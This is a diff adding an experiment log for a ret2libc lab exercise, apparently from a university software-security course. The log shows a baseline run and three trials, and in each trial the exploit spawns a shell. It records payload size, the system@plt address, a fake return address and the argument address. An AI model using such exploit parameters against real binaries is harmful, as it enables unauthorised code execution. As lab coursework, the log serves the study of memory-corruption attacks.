@@ -1,0 +1,53 @@
+# ret2libc1 基线 + 3 次重复
+2026-12-10T09:14:16+08:00
+
+## 基线（正常输入 hello）
+RET2LIBC >_<
+
+baseline rc=0
+
+
+===== trial 1 =====
+RET2LIBC >_<
+PWNED
+uid=1000(wanglitong26) gid=1000(wanglitong26) groups=1000(wanglitong26),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+SHELL_OK
+[+] payload   : 125 bytes
+[+] system@plt: 0x08048460
+[+] fake ret  : 0xdeadbeef
+[+] arg       : 0x08048720
+[+] binary    : /home/wanglitong26/projects/软件安全实验2A/experiments/prep-ret2libc1/work/ret2libc1
+
+[+] target return code: -11
+[+] result: SUCCESS (SHELL_OK observed)
+trial 1 script rc=0
+
+===== trial 2 =====
+RET2LIBC >_<
+PWNED
+uid=1000(wanglitong26) gid=1000(wanglitong26) groups=1000(wanglitong26),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+SHELL_OK
+[+] payload   : 125 bytes
+[+] system@plt: 0x08048460
+[+] fake ret  : 0xdeadbeef
+[+] arg       : 0x08048720
+[+] binary    : /home/wanglitong26/projects/软件安全实验2A/experiments/prep-ret2libc1/work/ret2libc1
+
+[+] target return code: -11
+[+] result: SUCCESS (SHELL_OK observed)
+trial 2 script rc=0
+
+===== trial 3 =====
+RET2LIBC >_<
+PWNED
+uid=1000(wanglitong26) gid=1000(wanglitong26) groups=1000(wanglitong26),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+SHELL_OK
+[+] payload   : 125 bytes
+[+] system@plt: 0x08048460
+[+] fake ret  : 0xdeadbeef
+[+] arg       : 0x08048720
+[+] binary    : /home/wanglitong26/projects/软件安全实验2A/experiments/prep-ret2libc1/work/ret2libc1
+
+[+] target return code: -11
+[+] result: SUCCESS (SHELL_OK observed)
+trial 3 script rc=0
